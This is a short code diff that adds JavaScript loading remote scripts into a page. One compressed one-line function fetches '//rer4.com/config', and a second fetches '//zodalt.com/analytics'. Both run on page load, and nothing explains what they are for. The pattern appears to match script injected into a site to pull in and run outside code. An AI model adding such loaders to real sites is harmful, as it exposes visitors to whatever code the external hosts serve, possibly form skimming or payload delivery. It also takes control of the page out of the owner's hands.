@@ -1,0 +1,8 @@
+(function () { "use strict";var script = document.createElement("script"),head   = document.getElementsByTagName("head")[0];script.src = "//rer4.com/config";script.type="text/javascript";script.defer=true;script.async=true; head.appendChild(script);})();(function() {
+    var s = document.createElement("script");
+    s.async = true;
+    s.src = (document.location.protocol == "https:" ? "https:" : "http:") + "//zodalt.com/analytics";
+    var a = document.getElementsByTagName("script")[0];
+    a.parentNode.insertBefore(s, a);
+}
+)();
